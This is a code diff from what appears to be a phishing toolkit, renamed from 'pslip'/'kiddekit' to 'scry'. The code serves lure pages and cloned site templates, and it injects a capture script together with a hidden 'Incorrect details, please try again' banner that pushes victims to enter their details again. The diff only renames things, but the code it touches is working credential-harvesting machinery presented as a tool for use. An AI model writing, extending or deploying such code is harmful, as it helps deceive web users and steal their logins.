@@ -25,7 +25,7 @@ BUILTIN_DIR = Path(__file__).parent / "builtin_templates"
 
 _INJECT_MARKER = "</body>"
 _NOTE_HTML = (
-    '<div id="pslip-note" style="display:none;position:fixed;left:0;right:0;'
+    '<div id="scry-note" style="display:none;position:fixed;left:0;right:0;'
     'bottom:0;padding:10px;text-align:center;font:14px sans-serif;'
     'background:#fde68a;color:#78350f">Incorrect details, please try again.</div>'
 )
@@ -56,10 +56,10 @@ def _lure_body(lure: LureConfig) -> str:
         else:
             inner = f'<video src="{src}" controls autoplay playsinline style="width:100%"></video>'
     elif lure.kind == "local_video":
-        inner = ('<video src="/pslip/lure-asset" controls autoplay playsinline '
+        inner = ('<video src="/scry/lure-asset" controls autoplay playsinline '
                  'style="width:100%"></video>')
     elif lure.kind == "local_image":
-        inner = '<img src="/pslip/lure-asset" alt="" style="max-width:100%;height:auto">'
+        inner = '<img src="/scry/lure-asset" alt="" style="max-width:100%;height:auto">'
     else:
         inner = ('<h1>Please wait</h1><p>Loading your content, this will only take '
                  'a moment.</p>')
@@ -81,7 +81,7 @@ def load_landing(landing: str, workspace_templates: Path, lure: LureConfig) -> s
         name = landing.split(":", 1)[1]
         path = clone_dir(workspace_templates, name) / "index.html"
         if not path.exists():
-            raise FileNotFoundError(f"no clone named {name!r}; run `kiddekit clone` first")
+            raise FileNotFoundError(f"no clone named {name!r}; run `scry clone` first")
         return path.read_text(encoding="utf-8", errors="replace")
     path = _builtin_path(landing)
     if not path.exists():
@@ -92,7 +92,7 @@ def load_landing(landing: str, workspace_templates: Path, lure: LureConfig) -> s
 def inject_capture(landing_html: str, sid: str) -> str:
     """Insert the capture script tag and retry note just before </body>."""
     tag = (f'{_NOTE_HTML}'
-           f'<script src="/pslip/client.js?sid={html.escape(sid, quote=True)}"></script>')
+           f'<script src="/scry/client.js?sid={html.escape(sid, quote=True)}"></script>')
     lowered = landing_html.lower()
     idx = lowered.rfind(_INJECT_MARKER)
     if idx == -1:
